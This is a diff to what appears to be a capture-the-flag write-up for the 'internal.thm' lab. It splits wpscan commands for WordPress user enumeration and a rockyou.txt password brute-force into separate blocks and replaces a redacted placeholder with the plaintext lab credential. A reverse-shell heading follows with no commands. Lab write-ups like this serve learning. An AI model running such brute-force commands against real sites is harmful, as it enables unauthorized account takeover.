@@ -73,12 +73,19 @@ gobuster dir -u http://internal.thm -w /usr/share/wordlists/dirbuster/directory-
 ### WordPress User & Password Enumeration
 Using `wpscan` against `http://internal.thm/blog`, the valid username `admin` was identified, followed by a dictionary attack using `rockyou.txt`:
 
+
+Users Enumeration
 ```bash
 wpscan --url http://internal.thm/blog -e u
+```
+
+Password Brute-Force
+
+```bash
 wpscan --url http://internal.thm/blog -U admin -P /usr/share/wordlists/rockyou.txt
 ```
 
-* **Discovered Credentials:** `admin : <REDACTED_PASSWORD>`
+* **Discovered Credentials:** `admin : my2boys
 
 ### Reverse Shell via Theme Editor
 1. Authenticated to `http://internal.thm`.
